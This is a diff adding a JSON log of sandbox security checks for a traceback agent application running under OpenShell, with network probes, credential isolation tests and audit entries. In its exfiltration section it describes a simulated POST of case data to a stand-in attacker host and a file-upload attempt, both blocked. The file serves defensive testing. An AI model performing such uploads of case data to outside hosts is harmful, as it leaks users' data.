@@ -1,0 +1,66 @@
+{
+  "date": "2026-10-14",
+  "openshell": "0.1.4 (Homebrew), compute driver vm (MicroVM, Hypervisor.framework); VM sandboxes have no network interface",
+  "image": "deploy/hosted/Dockerfile built with Podman, exported as rootfs tar (--from ./traceback-rootfs.tar)",
+  "policy": "deploy/openshell/traceback-policy.yaml + provider profiles deploy/openshell/nebius-token-factory.yaml, tavily.yaml",
+  "credentials": "Keys stored by `openshell provider create` (scripts/openshell_providers.py); the sandbox sees a 57-character placeholder, not the key",
+  "probe_results": [
+    {
+      "attempt": "GET https://example.com",
+      "result": "blocked (Errno 13 at network layer)"
+    },
+    {
+      "attempt": "GET api.tokenfactory.nebius.com/v1/models",
+      "result": "403 policy_denied (L7 REST rule)"
+    },
+    {
+      "attempt": "POST api.tokenfactory.nebius.com/v1/chat/completions",
+      "result": "200 allowed, real call"
+    },
+    {
+      "attempt": "POST api.tavily.com/search",
+      "result": "200 allowed"
+    },
+    {
+      "attempt": "POST api.tavily.com/crawl",
+      "result": "403 policy_denied"
+    },
+    {
+      "attempt": "Nebius credential sent to api.tavily.com",
+      "result": "403 credential_endpoint_mismatch"
+    }
+  ],
+  "full_agent_in_sandbox": {
+    "date": "2026-10-14",
+    "launcher": "deploy/openshell/run-agent.sh (app.main with agent loop, port forwarded via `openshell forward`)",
+    "health": "{\"status\":\"ok\",\"stage\":\"agent\",\"cloud\":\"enabled_requires_plan\",\"agent_loop\":\"on\"}",
+    "browser_loop": {
+      "result": "passed",
+      "seconds_to_contact_card": 45.8,
+      "seconds_to_exported_draft": 52.7,
+      "external_page_requests": 0,
+      "page_errors": 0
+    },
+    "openshell_audit_allowed": [
+      "5x POST api.tokenfactory.nebius.com/v1/chat/completions (policy _provider_traceback_nebius, l7)",
+      "1x POST api.tavily.com/search (policy _provider_traceback_tavily, l7)"
+    ],
+    "exfiltration_attempts_from_running_agent_sandbox": [
+      {
+        "attempt": "POST case data to https://attacker.example/upload",
+        "result": "blocked; log: NET:REFUSE DENIED attacker.example [policy_dns_ineligible], NET:OPEN DENIED python3.14 -> attacker.example:443"
+      },
+      {
+        "attempt": "POST https://api.tokenfactory.nebius.com/v1/files",
+        "result": "403 policy_denied (rule POST /v1/files)"
+      }
+    ],
+    "defect_found": "First in-sandbox run: model returned message_scope_indices [2] for a one-entry stop list -> invalid_scope_reference. Fixed by bounding index maximum in the per-goal JSON schema; out-of-range message indices are dropped, commitment indices still rejected."
+  },
+  "host_setup_notes": [
+    "brew install e2fsprogs (VM rootfs formatting)",
+    "gateway.toml: compute_driver = \"vm\", allow_driver_config = true",
+    "VM driver could not read Podman local images on macOS; rootfs tar export used instead",
+    "Landlock blocked /app until filesystem_policy listed it"
+  ]
+}
